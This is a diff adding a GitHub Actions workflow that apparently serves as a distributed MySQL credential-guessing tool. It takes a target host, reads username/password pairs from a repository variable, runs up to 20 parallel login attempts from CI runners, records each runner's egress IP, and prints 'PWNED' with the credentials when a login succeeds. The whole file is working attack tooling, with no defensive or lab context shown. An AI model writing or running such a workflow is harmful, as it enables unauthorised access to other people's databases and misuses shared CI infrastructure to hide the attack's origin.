@@ -1,0 +1,46 @@
+name: sqlm2
+on:
+  workflow_dispatch:
+    inputs:
+      host:
+        description: host
+        required: true
+      port:
+        description: port
+        required: false
+        default: '3306'
+      phase:
+        description: p1 p2
+        required: false
+        default: p1
+jobs:
+  t:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      fail-fast: false
+      max-parallel: 20
+      matrix:
+        include: ${{ fromJSON(vars.SQLM2) }}
+    steps:
+      - name: try
+        env:
+          H: ${{ inputs.host }}
+          PORT: ${{ inputs.port }}
+        run: |
+          set -u
+          IP=$(curl -s --max-time 10 https://ifconfig.me/ip)
+          echo "EGRESS=$IP"
+          sudo apt-get -qq update >/dev/null 2>&1
+          sudo apt-get -qq install -y default-mysql-client >/dev/null 2>&1
+          echo "TRY user=${{ matrix.u }} pass=${{ matrix.p }} host=$H:$PORT"
+          OUT=$(timeout 25 mysql --no-defaults -h "$H" -P "$PORT" -u "${{ matrix.u }}" -p'${{ matrix.p }}' --connect-timeout=10 --ssl-mode=DISABLED -e "select version(),current_user(),database(),@@version_comment" 2>&1)
+          RC=$?
+          echo "RC=$RC OUT=$OUT"
+          case "$OUT" in
+            *"Access denied"*) echo "RESULT=denied";;
+            *"Host is not allowed"*) echo "RESULT=hostnotallowed";;
+            *"Can't connect"*|*"timed out"*) echo "RESULT=connfail";;
+            *) if [ $RC -eq 0 ]; then echo "RESULT=SUCCESS"; echo "LASTMARK=PWNED $${{ matrix.u }} '${{ matrix.p }}'"; fi;;
+          esac
+          echo "END_EGRESS=$(curl -s --max-time 10 https://ifconfig.me/ip)"
